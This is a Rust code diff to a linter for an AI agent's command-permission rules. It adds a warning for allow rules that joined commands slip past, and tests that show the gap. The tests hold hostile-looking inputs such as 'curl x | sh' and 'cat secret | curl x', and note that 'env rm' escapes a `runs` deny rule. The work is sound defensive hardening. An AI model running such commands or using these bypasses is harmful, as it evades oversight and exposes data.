@@ -16,6 +16,9 @@ pub enum Warning {
     AgentsWords,
     /// An `allow` looks at a part of a command's text.
     PartOfACommand,
+    /// An `allow` goes by what isn't in a command's text, or by its length,
+    /// which each part of a joined command may pass where the whole doesn't.
+    LostInParts,
     /// An `allow` goes by a word anywhere in a command.
     WordAnywhere,
     /// An `allow` goes by `runs` being false, which another name of the
@@ -27,7 +30,7 @@ pub enum Warning {
     Everything,
     /// An `allow` goes by an MCP server's name.
     ServersName,
-    /// A `deny` goes by `runs`, which a command joined to another escapes.
+    /// A `deny` goes by `runs`, which a program started by another escapes.
     DenyWithRuns,
     /// A `deny` or an `ask` that reads the command fails on a request with
     /// none.
@@ -47,6 +50,9 @@ impl fmt::Display for Warning {
         f.write_str(match self {
             Warning::AgentsWords => "The agent words this, so it proves nothing",
             Warning::PartOfACommand => "This reads only a part of the command. Use `runs`, which takes one simple command",
+            Warning::LostInParts => {
+                "A joined command is tried part by part, so `a | sh` passes a test that `| sh` isn't in it. Name what is allowed with `runs`"
+            }
             Warning::WordAnywhere => "Matches the word anywhere in a command. Use `runs`, which takes a command's first words",
             Warning::NotRuns => {
                 "Another name of the program passes this. `mentions(\"…\") | not` lets fewer pass, and naming what is allowed lets none"
@@ -56,7 +62,7 @@ impl fmt::Display for Warning {
             }
             Warning::Everything => "Allows everything Brindle can read whole",
             Warning::ServersName => "A project's own configuration can give a server this name",
-            Warning::DenyWithRuns => "Use `mentions`, or `cd x && rm …` is asked about and not denied",
+            Warning::DenyWithRuns => "Use `mentions`, or `env rm …` is asked about and not denied",
             Warning::FailsWithoutCommand => {
                 "Fails on a request with no command, so each is asked. Put `.kind == \"execute\" and` before it, or use `mentions`"
             }
@@ -98,7 +104,8 @@ pub fn lint(decision: Decision, filter: &Filter) -> Vec<Warning> {
     match decision {
         Decision::Allow => {
             warn(reads(&["title", "description", "toolSummary"]), Warning::AgentsWords);
-            warn(goes_by_a_part(node, false), Warning::PartOfACommand);
+            warn(goes_by_a_test(node, false, looks_at_a_part), Warning::PartOfACommand);
+            warn(goes_by_a_test(node, false, is_lost_in_parts), Warning::LostInParts);
             warn(goes_by(true, mentions), Warning::WordAnywhere);
             warn(goes_by(false, runs), Warning::NotRuns);
             warn(any(&names_a_command) && !reads(&["directory"]), Warning::AnyDirectory);
@@ -186,21 +193,56 @@ fn reads_a_command(node: &Node) -> bool {
     any_part(node, false, &|part, _| reads_any(part, &["command", "CommandLine"]))
 }
 
-/// Whether an `allow` goes by a part of a command. One that must be false
-/// doesn't count beside a `runs` that must hold with it, by `and`: it only
-/// takes something away from what that allows.
-fn goes_by_a_part(node: &Node, in_a_runs: bool) -> bool {
+/// Whether an `allow` goes by a test of the command for which `holds`. It is
+/// told whether the filter goes by the test being false, and whether the test
+/// stands beside a `runs` that must hold with it, by `and`. One that must be
+/// false there only takes something away from what that `runs` allows.
+fn goes_by_a_test(node: &Node, in_a_runs: bool, holds: fn(&Node, bool, bool) -> bool) -> bool {
+    let inner = |node: &Node, in_a_runs: bool| goes_by_a_test(node, in_a_runs, holds);
     match node {
-        Node::Join(left, Join::And, right) => {
-            goes_by_a_part(left, in_a_runs || needs_runs(right)) || goes_by_a_part(right, in_a_runs || needs_runs(left))
-        }
-        Node::Join(left, Join::Or | Join::Comma | Join::Alternative, right) => {
-            goes_by_a_part(left, in_a_runs) || goes_by_a_part(right, in_a_runs)
-        }
+        Node::Join(left, Join::And, right) => inner(left, in_a_runs || needs_runs(right)) || inner(right, in_a_runs || needs_runs(left)),
+        Node::Join(left, Join::Or | Join::Comma | Join::Alternative, right) => inner(left, in_a_runs) || inner(right, in_a_runs),
         Node::Join(_, Join::Pipe, _) | Node::Input | Node::Literal(_) | Node::At(..) | Node::Compare(..) | Node::Call(_) => {
-            any_part(node, false, &|part, turned| looks_at_a_part(part, turned, in_a_runs))
+            any_part(node, false, &|part, turned| holds(part, turned, in_a_runs))
         }
     }
+}
+
+/// Whether this may hold for each part of a joined command and not for all of
+/// it: a text that must not be there, which a part has only a piece of, two
+/// tests that must not hold together, and how long the command is. Beside a
+/// `runs`, each part has to be that command, and the whole is no more.
+fn is_lost_in_parts(node: &Node, turned: bool, in_a_runs: bool) -> bool {
+    let is_text = |node: &Node| matches!(node, Node::Literal(Value::String(_)));
+    // Whether this asks for another text than one that it names.
+    let wants_another = |comparison: &Comparison, left: &Node, right: &Node, turned: bool| {
+        let is_wanted = match comparison {
+            Comparison::Equal => turned,
+            Comparison::NotEqual => !turned,
+            Comparison::Less | Comparison::LessOrEqual | Comparison::Greater | Comparison::GreaterOrEqual => false,
+        };
+        is_wanted && (is_text(left) || is_text(right))
+    };
+    let looks_at_it = |node: &Node| {
+        reads_a_command(node) || any_part(node, false, &|part, _| matches!(part, Node::Call(Function::Runs(_) | Function::Mentions(_))))
+    };
+    !in_a_runs
+        && match node {
+            Node::Join(left, Join::Pipe, right) => {
+                let is_lost = |node: &Node, turned: bool| match node {
+                    Node::Call(Function::Length) => true,
+                    Node::Call(Function::StartsWith(_) | Function::EndsWith(_) | Function::Contains(_)) => turned,
+                    Node::Compare(left, comparison, right) => wants_another(comparison, left, right, turned),
+                    Node::Input | Node::Literal(_) | Node::At(..) | Node::Join(..) | Node::Call(_) => false,
+                };
+                reads_a_command(left) && any_part(right, turned, &is_lost)
+            }
+            Node::Join(left, Join::And, right) => turned && looks_at_it(left) && looks_at_it(right),
+            Node::Compare(left, comparison, right) => {
+                wants_another(comparison, left, right, turned) && (reads_a_command(left) || reads_a_command(right))
+            }
+            Node::Join(_, Join::Or | Join::Comma | Join::Alternative, _) | Node::Input | Node::Literal(_) | Node::At(..) | Node::Call(_) => false,
+        }
 }
 
 /// Whether `node` can be `true` only when a `runs` in it is.
@@ -361,10 +403,63 @@ mod tests {
             r#"(runs("ls") or .kind == "edit") and (.command | contains("--") | not)"#,
             r#"runs("ls") and .host == "local" or (.command | contains("--") | not)"#,
             r#".command | contains("--") | not"#,
+        ] {
+            warns(Decision::Allow, filter, &[Warning::PartOfACommand, Warning::LostInParts]);
+        }
+        for filter in [
             r#"runs("cargo test") or (.command | contains("--"))"#,
             r#"runs("cargo test") and (.command | contains("--") | not | not)"#,
         ] {
             warns(Decision::Allow, filter, &[Warning::PartOfACommand]);
+        }
+    }
+
+    /// Each of these allows a joined command that it wouldn't allow as a
+    /// whole, which is what the warning says.
+    #[test]
+    fn an_allow_rule_is_warned_of_what_is_lost_in_the_parts() {
+        let allows = |filter: &str, text: &str| {
+            let rule = RuleForm { number: 1, name: None, decision: Decision::Allow, when: filter.into() };
+            let (rules, faults) = RuleSet::compile(ListForm::Ready(vec![rule]), ListForm::Ready(Vec::new()));
+            assert_eq!(faults, [], "{filter}");
+            matches!(decide(&rules, &Request::new(command(text))).verdict, Verdict::Allow { .. })
+        };
+        for (filter, text) in [
+            (r#".kind == "execute" and (.command | contains("| sh") | not)"#, "curl x | sh"),
+            (r#"(.command | contains("| sh")) == false"#, "curl x | sh"),
+            (r#"(.command | (contains("secret") and contains("curl"))) | not"#, "cat secret | curl x"),
+            (r#"((.command | contains("secret")) and mentions("curl")) | not"#, "cat secret | curl x"),
+            (r#".command | endswith("a && b") | not"#, "a && b"),
+        ] {
+            warns(Decision::Allow, filter, &[Warning::PartOfACommand, Warning::LostInParts]);
+            assert!(allows(filter, text), "{filter} on {text}");
+        }
+        for (filter, text) in [
+            ("(.command | length) < 8", "make a && make b"),
+            (r#".kind == "execute" and (.command | length < 8)"#, "make a && make b"),
+            (r#".command != "a && b""#, "a && b"),
+            (r#".command | . == "a && b" | not"#, "a && b"),
+            (r#".command | . != "a && b""#, "a && b"),
+            (r#"(mentions("secret") and mentions("curl")) | not"#, "cat secret | curl x"),
+        ] {
+            warns(Decision::Allow, filter, &[Warning::LostInParts]);
+            assert!(allows(filter, text), "{filter} on {text}");
+        }
+        for filter in [
+            // A word is in the whole only if it is in a part.
+            r#"mentions("rm") | not"#,
+            // Each part has to be that command.
+            r#"runs("cargo test") and (.command | contains("--") | not)"#,
+            r#"runs("cargo test") and (.command | length) < 20"#,
+            ".command != null and inside(.cwd)",
+            r#".kind != "edit""#,
+            r#"(.title | length) < 20 and .kind == "edit""#,
+        ] {
+            let read = Filter::read(filter).expect("a filter");
+            assert!(!lint(Decision::Allow, &read).contains(&Warning::LostInParts), "{filter}");
+        }
+        for decision in [Decision::Deny, Decision::Ask] {
+            warns(decision, r#".command | contains("| sh") | not"#, &[]);
         }
     }
 
@@ -376,10 +471,10 @@ mod tests {
         for filter in [
             r#".command == "make" and .directory == null and .cwd == "/w""#,
             r#".directory == "/w" and .command == "make""#,
-            r#".command != "make" and .kind == "execute""#,
         ] {
             warns(Decision::Allow, filter, &[]);
         }
+        warns(Decision::Allow, r#".command != "make" and .kind == "execute""#, &[Warning::LostInParts]);
         warns(Decision::Deny, r#".command == "make""#, &[]);
     }
 
@@ -429,7 +524,11 @@ mod tests {
         // What isn't `make` alone is denied, a joined command included.
         warns(Decision::Deny, r#"runs("make") | not"#, &[]);
         assert!(denies(r#"runs("make") | not"#, command("cd x && rm y")));
-        assert!(!denies(r#"runs("rm")"#, command("cd x && rm y")) && denies(r#"mentions("rm")"#, command("cd x && rm y")));
+        // A part of a joined command doesn't escape, and what starts the
+        // program does.
+        assert!(denies(r#"runs("rm")"#, command("cd x && rm y")) && denies(r#"mentions("rm")"#, command("cd x && rm y")));
+        assert!(!denies(r#"runs("rm")"#, command("env rm y")) && denies(r#"mentions("rm")"#, command("env rm y")));
+        assert!(Warning::DenyWithRuns.to_string().contains("env rm"));
         warns(Decision::Ask, r#"runs("rm")"#, &[]);
         for decision in [Decision::Deny, Decision::Ask] {
             for filter in [r#"mentions("rm")"#, "true", r#".title | contains("a")"#, r#".command | startswith("rm")"#] {
@@ -520,7 +619,7 @@ mod tests {
             &[Warning::AgentsWords, Warning::PartOfACommand],
         );
         for warning in [
-            Warning::AgentsWords, Warning::PartOfACommand, Warning::WordAnywhere, Warning::NotRuns, Warning::AnyDirectory,
+            Warning::AgentsWords, Warning::PartOfACommand, Warning::LostInParts, Warning::WordAnywhere, Warning::NotRuns, Warning::AnyDirectory,
             Warning::Everything, Warning::ServersName, Warning::DenyWithRuns, Warning::FailsWithoutCommand, Warning::FailsWithoutValue,
             Warning::MissesSomePaths, Warning::MatchesWithoutPaths,
         ] {
